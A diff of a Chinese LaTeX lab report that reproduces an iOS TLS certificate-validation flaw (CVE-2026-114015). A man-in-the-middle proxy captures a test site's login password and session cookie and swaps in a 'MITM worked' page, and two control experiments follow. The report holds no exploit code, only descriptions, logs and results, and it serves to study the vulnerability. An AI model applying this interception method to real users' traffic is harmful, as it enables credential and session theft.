-Safari 再次访问测试网站时，代理日志记录了 TLS 握手成功、HTTP 请求转发以及状态码 200。图 10 为代理日志，图 11 仅保留与测试域名相关的记录。
+\shot{fig18}{提交登录表单后浏览器携带的会话标识}[
+  \logboxes{2092}{604}{550/303/659/582}]
 
-\shot{fig10}{测试域名的 TLS 握手与请求转发日志}
-
-\shot{fig11}{按测试域名筛选的握手记录与 HTTP 200 响应}
-
-代理从目标网站取得了 4 张证书。日志显示，本次连接使用 TLS 1.3，协商的密码套件为 \texttt{TLS\_AES\_128\_GCM\_SHA256}。Safari 加载了登录页，期间未显示证书警告。HTTP 200 表明请求得到了成功响应，代理实际能读到哪些内容还需结合数据库记录判断。
-
-\clearpage
-\renewcommand{\shotwidth}{.93}
-\setlength{\intextsep}{7pt}
-\section{漏洞攻击实验}
-
-\subsection{代理可读取的请求信息}
-
-
-
-\phonepair{fig12}{iPhone 加载 demo.guru99.com 登录页（顶部提示条为 Safari 隐私功能提示）}%
-  {在 Safari 的无痕浏览标签页中打开登录页后，手机显示了图 12 所示的页面。}%
-  {图 13 列出了代理保存的网站请求。图 14 中的 \texttt{Referer} 字段指向带有 \texttt{?t=check5} 标记的登录页，可以据此将数据库中的请求与这次访问对应起来。}
-
-
-
-\shot{fig13}{SQLite 中捕获的 demo.guru99.com 请求列表}
-
-\shot{fig14}{SQLite 中捕获的请求头（User-Agent、Referer、Cookie 等）}
-
-代理记录中可以直接读出请求的网址、浏览器标识（\texttt{User-Agent}）、来源页面（\texttt{Referer}）和 Cookie。这些记录表明，代理能够读取 HTTP 请求头中的具体字段。
+这些记录表明，
+中间人能够读取登录密码和会话标识。
+手机与中间人之间的通信仍经过 TLS 加密，
+但中间人作为连接的一端可以读取解密后的内容。
 
 \clearpage
-\setlength{\intextsep}{5pt}
-\subsection{登录密码与会话标识}
+\setlength{\intextsep}{9pt}
+\subsection{通信完整性}
 
-登录测试使用网站公开提供的账号，用户名和密码均为 \texttt{tutorial}。
+两次访问中，
+Safari 地址栏均显示 \testSite{}。
+如\figref{page-comparison} 所示，
+首次访问时页面显示登录表单，
+再次访问时则显示 \texttt{MITM worked}。
 
+\begin{figure}[H]
+  \centering
+  \begin{subfigure}[t]{.47\linewidth}
+    \centering
+    \vspace{0pt}
+    \includegraphics[width=\linewidth]{img/fig12.png}
+    \caption{首次访问时的登录页}\label{fig:comparison-login}
+  \end{subfigure}\hfill
+  \begin{subfigure}[t]{.47\linewidth}
+    \centering
+    \vspace{0pt}
+    \includegraphics[width=\linewidth]{img/fig19.png}
+    \caption{再次访问时的替代页}\label{fig:fig19}
+  \end{subfigure}
+  \caption{Safari 在同一域名下显示的两种页面}
+  \label{fig:page-comparison}
+\end{figure}
 
+同一网站也可能因登录状态不同而返回不同页面。
+为确定第二次访问时页面确实来自中间人攻击，
+需要查询此次请求对应的响应日志。
 
-\phonepair{fig15}{iPhone 显示 Login Successfully}%
-  {提交表单后，Safari 显示登录成功（图 15）。}%
-  {在同一次登录的 POST 请求中，数据库记录的用户名和密码与手机上输入的内容一致（图 16）。}
+\shot{fig20}{第二次访问登录页时的响应日志}[
+  \logboxes{2130}{198}{1060/126/1432/155}]
 
-
-
-\shot{fig16}{SQLite 中捕获的 POST 请求体（\texttt{userName=tutorial}、\texttt{password=tutorial}）}
-
-图 17 显示网站通过响应头 \texttt{Set-Cookie} 下发会话标识 \texttt{PHPSESSID}。图 18 显示浏览器在后续请求中通过 Cookie 发回该标识。
-
-\shot{fig17}{SQLite 中捕获的 \texttt{Set-Cookie} 响应头，包含 \texttt{PHPSESSID} 会话标识}
-
-\shot{fig18}{SQLite 中后续请求携带的 \texttt{PHPSESSID} Cookie}
-
-代理既能读取登录时提交的密码，也能读取登录后用于识别会话的 Cookie。这里的“明文”指代理处理并保存的内容。手机与代理之间传输的数据仍经过 TLS 加密。
-
-\clearpage
-\renewcommand{\shotwidth}{1}
-\setlength{\intextsep}{12pt}
-\subsection{网页内容被替换}
-
-
-
-\phonepair[.47]{fig19}{Safari 显示测试域名和代理返回的 \texttt{MITM worked} 页面}%
-  {在页面替换实验中，代理向浏览器返回预设页面。图 19 记录了 Safari 中的实际显示结果。}%
-  {图 20 中带有 \texttt{?t=tamper1} 标记的请求对应本次访问。日志中的 \texttt{served page} 表明代理返回了预设页面。}
-
-
-
-\shot{fig20}{代理返回预设页面的日志（\texttt{?t=tamper1}）}
-
-对比图 12 和图 19，Safari 地址栏中的域名均为 \texttt{demo.guru99.com}，但原来的登录表单已变为 \texttt{MITM worked}。结合图 20 的日志，可以确认代理替换了浏览器收到的页面。
-
-\clearpage
-\section{对照结果与实验局限}
-
-\subsection{不同客户端对同一证书链的反应}
-
-对同一测试域名和异常证书链，curl 在解析证书时报告 \texttt{field missing}（图 5），iPhone 上的 Safari 则成功加载了页面（图 12）。由于 curl 通过 CONNECT 隧道接入，Safari 则通过透明代理接入，两次测试同时改变了客户端和接入方式。仅凭这组结果无法确定具体的出错环节。
-
-\subsection{iPhone 对自签名证书的反应}
-
-为检验这台 iPhone 是否也会接受未经信任的自签名证书，实验使用了程序的对照模式（\texttt{-control}）。图 21 记录了该模式的启动状态。
-
-\shot{fig21}{\texttt{-control} 模式启动，发送可解析的自签名叶证书}
-
-图 22 显示，iPhone 在此次连接中拒绝了证书，TLS 握手失败。
-
-\shot{fig22}{\texttt{-control} 模式下 iPhone 拒绝证书：\texttt{unknown certificate}}
-
-下列日志记录了握手失败的原因和加入白名单的域名。
-
-\begin{lstlisting}[style=reportLog]
-transparent TLS handshake failed ... remote error: tls: unknown certificate
-whitelisted ipv4.icanhazip.com for client 192.168.0.110 after failed TLS handshake
-\end{lstlisting}
-
-iPhone 在此次对照中拒绝了结构完整的自签名证书。
+\figref{fig20} 中，
+登录页请求与随后出现的 \texttt{served page} 记录属于同一条连接，
+漏洞验证程序返回的内置页面\cite{xavier} 与 Safari 显示的内容一致。
+由此可见，
+中间人确实在地址栏中的域名保持不变的前提下，
+替换了浏览器收到的页面。
 
 \clearpage
-\section*{参考文献}\addcontentsline{toc}{section}{参考文献}
-\small\raggedright\setlength{\parskip}{.5em}
+\setlength{\intextsep}{6pt}
+\subsection{对照实验结果}
 
-[1] Apple. 关于 iOS 27.3.1 和 iPadOS 27.3.1 的安全性内容[EB/OL]. 2026-12-21. \url{https://support.apple.com/zh-cn/150281}.
+\textbf{证书对照。}
+同一台 iPhone 上的 Safari 拒绝了普通自签名证书，
+握手以 \texttt{unknown certificate} 错误终止（\figref{fig22}）。
+可见该设备并未无条件接受所有不受信任的证书。
 
-[2] Apple. 关于 macOS Sequoia 15.8.5 的安全性内容[EB/OL]. 2026-12-21. \url{https://support.apple.com/zh-cn/150287}.
+\shot{fig22}{普通自签名证书对照中的握手失败记录}[
+  \logboxes{2110}{298}{1714/238/1998/266}]
 
-[3] 研究团队. AirDrop Me If You Can[EB/OL]. 2026-12-24.
+\textbf{客户端对照。}
+如\figref{fig5} 所示，
+\texttt{curl} 收到的状态码 200 表示 CONNECT 隧道建立成功。
+随后 OpenSSL 在解析异常证书时报告 \texttt{field missing}，
+TLS 握手随之终止。
+相比之下，
+Safari 接受了同一异常证书链并完成了握手。
+本次测试中，
+使用 OpenSSL 3.0.15 的 \texttt{curl} 未复现 Safari 的服务器身份认证失效现象。
 
-[4] 研究团队. AirDrop：Apple TLS 缺陷导致零点击打开文件（CVE-2026-114015）[EB/OL]. 2026-12-25.
+\renewcommand{\shotwidth}{.88}
+\shot{fig5}{\texttt{curl} 在证书解析阶段报告字段缺失}[
+  \logboxes{2090}{776}{811/686/1004/716}]
 
-[5] BoringSSL. Apple Advisory: December 21, 2026 (BoringSSL Not Affected)[EB/OL]. 2026-12-21. \url{https://boringssl.googlesource.com/boringssl/+/refs/heads/main/docs/advisories/2026-12-21.md}.
+\begin{table}[H]
+\centering
+\caption{Safari 实验与两组对照实验的 TLS 握手结果}
+\label{tab:handshake-results}
+\small\setstretch{1.25}
+\begin{tabularx}{\linewidth}{@{}lllX@{}}
+\toprule
+{\reportSong\bfseries 组别} & {\reportSong\bfseries 客户端} & {\reportSong\bfseries 证书条件} & {\reportSong\bfseries 握手结果} \\
+\midrule
+Safari 实验 & Safari（iOS 26.6） & 异常证书链 & 握手成功 \\
+证书对照 & Safari（iOS 26.6） & 普通自签名证书 & 拒绝证书 \\
+客户端对照 & \texttt{curl}（OpenSSL 3.0.15） & 异常证书链 & 证书解析失败 \\
+\bottomrule
+\end{tabularx}
+\end{table}
 
-[6] GitHub Advisory Database. GHSA-94qc-mq7w-44rx: Improper Certificate Validation in Apple BoringSSL[EB/OL]. 2026-12-21. \url{https://github.com/advisories/GHSA-94qc-mq7w-44rx}.
+如表~\ref{tab:handshake-results} 所示，
+在受测的 iOS 26.6 设备上，
+Safari 拒绝了普通自签名证书，
+却接受了中间人提供的异常证书链，
+而 \texttt{curl} 在解析同一异常证书链时终止了握手。
+结合 Safari 实验中的登录记录和页面变化可以看出，
+Safari 确实由于此漏洞未能正确验证服务器身份，
+与中间人建立了加密连接。
+从而导致中间人能够读取登录密码和会话标识，
+并替换浏览器接收的页面。
 
-[7] PoC 作者. CVE-2026-114015 概念验证程序[CP].
+\clearpage   
+\section{总结}
 
-[8] PoC 作者. CVE-2026-114015 概念验证程序原始版本[CP].
+本文从 iOS 的证书验证机制入手，
+分析了漏洞 CVE-2026-114015 的成因，
+解释了为何握手签名验证与证书信任评估可能针对不同的叶子证书。
+在此基础上，
+结合漏洞验证程序分析了中间人攻击的原理，
+说明了服务器身份认证失效对 HTTPS 通信机密性和完整性的影响。
+最后，
+本文以 Safari 为测试客户端设计了漏洞复现实验，
+并设置了证书和客户端两组对照实验，
+在运行 iOS 26.6 的 iPhone 17 上成功复现了该漏洞。
+
+\clearpage
+\input{references}
